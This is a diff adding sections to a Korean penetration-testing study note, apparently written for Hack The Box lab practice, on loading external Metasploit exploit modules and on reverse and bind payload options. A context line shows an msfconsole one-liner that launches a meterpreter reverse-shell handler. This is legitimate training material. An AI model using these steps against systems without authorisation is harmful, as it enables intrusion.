@@ -230,3 +230,87 @@ resource handler.rc
 # 커맨드라인에서 원라이너로 (스크립트 파일 없이)
 msfconsole -q -x "use exploit/multi/handler; set payload windows/x64/meterpreter_reverse_tcp; set LHOST <칼리IP>; set LPORT 4444; exploit -j"
 ```
+---
+
+## 9. 외부 Metasploit 모듈 등록
+
+SearchSploit이나 다른 곳에서 구한 **Metasploit용 모듈 파일**은 `msfconsole`의 `search`에 자동으로 추가되지 않는다. 모듈 종류에 맞는 디렉터리에 복사해야 한다.
+
+```bash
+# 현재 사용자 확인 — 모듈은 msfconsole을 실행할 사용자의 홈에 둔다
+whoami
+echo "$HOME"
+
+# exploit 모듈을 사용자 모듈 경로에 복사
+mkdir -p "$HOME/.msf4/modules/exploits/custom"
+cp ./<모듈파일>.rb "$HOME/.msf4/modules/exploits/custom/"
+
+# 파일 확인
+ls -l "$HOME/.msf4/modules/exploits/custom/"
+```
+
+```text
+# 파일을 복사한 뒤 msfconsole을 새로 시작했다면 바로 검색
+msfconsole -q
+search <모듈명>
+
+# msfconsole이 이미 실행 중일 때 파일을 추가했다면
+reload_all
+search <모듈명>
+
+# 검색 결과에 표시된 전체 경로로 선택
+use exploit/custom/<모듈명>
+info
+show options
+```
+
+`reload_all`은 모듈 목록을 다시 읽는다. 새로 시작한 `msfconsole`은 시작할 때 사용자 모듈을 읽으므로 보통 필요 없다. 모듈을 한 번 복사하면 같은 환경에서는 다시 복사할 필요가 없지만, 실습 머신이 초기화되면 파일도 사라질 수 있다.
+
+### 검색되지 않을 때
+
+```bash
+# 모듈을 복사한 사용자와 msfconsole을 실행한 사용자가 같은지 확인
+whoami
+echo "$HOME"
+ls -l "$HOME/.msf4/modules/exploits/custom/"
+```
+
+- `htb-student`의 홈에 복사하고 `root`로 `msfconsole`을 실행하면 서로 다른 `.msf4`를 본다.
+- 경로는 `modules/exploits/...`처럼 **모듈 종류별 디렉터리**를 포함해야 한다. `modules/` 바로 아래에 파일을 두지 않는다.
+- `reload_all` 후에도 없으면 `msfconsole`의 모듈 로드 오류를 확인한다. `.rb` 파일이라고 해서 모두 Metasploit 모듈인 것은 아니다.
+
+---
+
+## 10. 대상 주소와 페이로드 연결 방향
+
+`show options`는 **Module options**와 **Payload options**를 나눠 보여준다. 같은 화면의 포트라도 어느 연결에 쓰이는지 먼저 구분한다.
+
+| 옵션 | 의미 |
+| --- | --- |
+| `RHOSTS` | exploit 모듈이 요청을 보낼 대상 주소 또는 목록 |
+| `RPORT` | exploit 모듈이 접속할 서비스 포트 |
+| `RHOST` | bind 페이로드에 연결할 대상 주소. 단일 대상이면 보통 `RHOSTS`와 같음 |
+| `VHOST` | HTTP 요청의 `Host` 헤더에 넣을 사이트 이름 |
+| `TARGETURI` | 웹앱의 경로. 전체 URL이 아니라 `/` 또는 `/app/` 같은 경로 |
+| `LHOST` | reverse 페이로드가 되돌아올 주소 |
+| `LPORT` | 페이로드가 사용하는 포트. 어느 머신에서 열리는지는 연결 방향에 따라 다름 |
+
+```text
+reverse_tcp: 대상 → LHOST:LPORT
+             내 쪽에서 기다리고 대상이 연결한다.
+
+bind_tcp:    내 쪽 → RHOST:LPORT
+             대상에서 기다리고 내가 연결한다.
+```
+
+따라서 **reverse 페이로드의 `LPORT`는 내 리스너 포트**, **bind 페이로드의 `LPORT`는 대상이 열 셸 포트**다. `RPORT`는 exploit이 접근하는 서비스 포트이므로 셸 포트와 별개다.
+
+### 실행 결과 해석
+
+```text
+로그인 성공 → 업로드 성공 → 페이로드 실행 성공 → 세션 열림
+```
+
+앞 단계가 성공해도 **세션이 열렸다는 메시지가 없으면 셸 연결은 실패한 것**이다. bind 페이로드라면 Metasploit을 실행한 머신에서 대상의 `LPORT`까지 연결할 수 있는지 확인한다. reverse 페이로드라면 대상이 `LHOST:LPORT`에 도달할 수 있는지 확인한다.
+
+포트 포워딩을 사용하는 경우에는 서비스 요청과 셸 연결이 서로 다른 포트를 쓸 수 있다. 각 연결 경로는 [Pivoting And Tunneling](../pivoting-and-tunneling.md)의 SSH `-L` 부분에서 확인한다.
